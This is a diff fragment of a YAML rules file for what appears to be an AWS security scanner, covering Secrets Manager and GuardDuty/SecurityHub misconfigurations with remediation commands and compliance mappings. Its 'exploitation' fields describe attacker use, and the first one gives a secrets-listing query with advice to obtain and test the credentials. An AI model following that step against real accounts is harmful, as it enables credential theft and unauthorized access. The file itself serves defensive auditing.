+    exploitation: "aws secretsmanager list-secrets --query 'SecretList[?LastAccessedDate<`2024-01-01`].Name'. Unused secrets may still be valid credentials to databases, APIs, and services. Obtain and test these credentials for unauthorized access."
+    compliance:
+      - "SOC2-CC6.2"
+      - "PCI-DSS-8.1.4"
+    mitre_attack:
+      - "T1078"
+    references:
+      - "https://docs.aws.amazon.com/secretsmanager/latest/userguide/retrieving-secrets.html"
+
+  # ============================================================================
+  # GuardDuty / SecurityHub Rules (5)
+  # ============================================================================
+
+  - id: CR-AWS-GD-001
+    title: "GuardDuty not enabled"
+    severity: high
+    service: guardduty
+    resource_type: detector
+    description: "Amazon GuardDuty is not enabled in the account/region. GuardDuty is a threat detection service that continuously monitors for malicious activity and unauthorized behavior using ML, anomaly detection, and integrated threat intelligence."
+    impact: "Without GuardDuty, there is no automated threat detection for the AWS environment. Cryptocurrency mining, compromised credentials, unauthorized data access, and malicious reconnaissance go undetected."
+    remediation: "Enable GuardDuty: aws guardduty create-detector --enable. Enable additional protection features: S3 protection, EKS protection, Lambda protection, RDS protection, Malware protection. Enable across all regions."
+    exploitation: "Without GuardDuty: credential exfiltration, cryptomining on EC2, unauthorized API calls from unusual IPs, and DNS-based data exfiltration generate no alerts. Attackers operate without automated threat detection. Pacu, enumerate-iam, and other tools go undetected."
+    compliance:
+      - "CIS-AWS-4.1"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-11.4"
+      - "NIST-SI-4"
+    mitre_attack:
+      - "T1562.001"
+    references:
+      - "https://docs.aws.amazon.com/guardduty/latest/ug/guardduty_settingup.html"
+
+  - id: CR-AWS-GD-002
+    title: "AWS SecurityHub not enabled"
+    severity: high
+    service: guardduty
+    resource_type: hub
+    description: "AWS SecurityHub is not enabled. SecurityHub aggregates security findings from GuardDuty, Inspector, Macie, IAM Access Analyzer, Firewall Manager, and third-party tools, providing a unified security posture view."
+    impact: "Without SecurityHub, security findings are siloed across individual services. There is no central dashboard for security posture assessment, automated compliance checks, or cross-service finding correlation."
+    remediation: "Enable SecurityHub: aws securityhub enable-security-hub --enable-default-standards. Enable all standard compliance frameworks (CIS, PCI-DSS, AWS Foundational). Configure finding aggregation across regions."
+    exploitation: "Without centralized security monitoring, findings from individual services may not be correlated. An attacker triggering GuardDuty alerts in one service while attacking through another may go unnoticed without cross-service correlation."
+    compliance:
+      - "CIS-AWS-4.1"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-11.4"
+    mitre_attack:
+      - "T1562.001"
+    references:
+      - "https://docs.aws.amazon.com/securityhub/latest/userguide/securityhub-settingup.html"
+
+  - id: CR-AWS-GD-003
+    title: "GuardDuty findings not exported"
+    severity: medium
+    service: guardduty
+    resource_type: detector
+    description: "GuardDuty findings are not being exported to S3 or CloudWatch Events for long-term retention and integration with SIEM or ticketing systems. Findings are only retained in GuardDuty for 90 days."
+    impact: "Without finding export, security findings are lost after 90 days. Long-term trending, compliance auditing, and historical investigation are not possible. SIEM integration for correlation with other security data is unavailable."
+    remediation: "Configure finding export: aws guardduty create-publishing-destination --detector-id DET --destination-type S3 --destination-properties DestinationArn=BUCKET_ARN,KmsKeyArn=KEY_ARN. Configure CloudWatch Events rules for real-time SIEM forwarding."
+    exploitation: "Without finding export, security findings age out of GuardDuty. If investigation starts more than 90 days after an event, GuardDuty findings are lost. Attackers who maintain low-profile persistence benefit from limited finding retention."
+    compliance:
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.7"
+      - "NIST-AU-4"
+    mitre_attack:
+      - "T1562.001"
+    references:
+      - "https://docs.aws.amazon.com/guardduty/latest/ug/guardduty_exportfindings.html"
+
+  - id: CR-AWS-GD-004
+    title: "SecurityHub standards auto-enable not configured"
+    severity: medium
+    service: guardduty
+    resource_type: hub
+    description: "SecurityHub is not configured to automatically enable security standards for new member accounts. New accounts added to the organization do not automatically receive security standard compliance checks."
+    impact: "New accounts may operate without security standard compliance checks until manually enabled. This creates a window where new workloads are deployed without automated security posture assessment."
+    remediation: "Configure auto-enable: aws securityhub update-organization-configuration --auto-enable. Enable default standards (CIS, PCI-DSS, AWS Foundational) for all existing and future member accounts."
+    exploitation: "New accounts without SecurityHub standards are not checked for misconfigurations. Attackers who can create new accounts or resources in new accounts benefit from the absence of automated compliance checks."
+    compliance:
+      - "SOC2-CC7.2"
+      - "PCI-DSS-11.4"
+      - "NIST-SI-4"
+    mitre_attack:
+      - "T1562.001"
+    references:
+      - "https://docs.aws.amazon.com/securityhub/latest/userguide/securityhub-accounts-orgs.html"
+
+  - id: CR-AWS-GD-005
+    title: "GuardDuty delegated administrator not configured"
+    severity: medium
+    service: guardduty
+    resource_type: detector
+    description: "GuardDuty is not configured with a delegated administrator account for multi-account management. In AWS Organizations, a delegated admin centralizes GuardDuty management and finding aggregation."
+    impact: "Without a delegated administrator, GuardDuty must be managed independently in each account. Finding aggregation, threat detection across accounts, and centralized management are not available."
+    remediation: "Designate a delegated administrator: aws guardduty enable-organization-admin-status --admin-account-id SECURITY_ACCOUNT_ID. Configure the admin account to auto-enable GuardDuty in all member accounts."
+    exploitation: "Without centralized GuardDuty management, threat detection is fragmented. Cross-account attack patterns are harder to detect. An attacker pivoting between accounts may trigger findings in multiple accounts that are never correlated."
+    compliance:
+      - "SOC2-CC7.2"
+      - "PCI-DSS-11.4"
+      - "NIST-SI-4"
+    mitre_attack:
+      - "T1562.001"
+    references:
+      - "https://docs.aws.amazon.com/guardduty/latest/ug/guardduty_organizations.html"
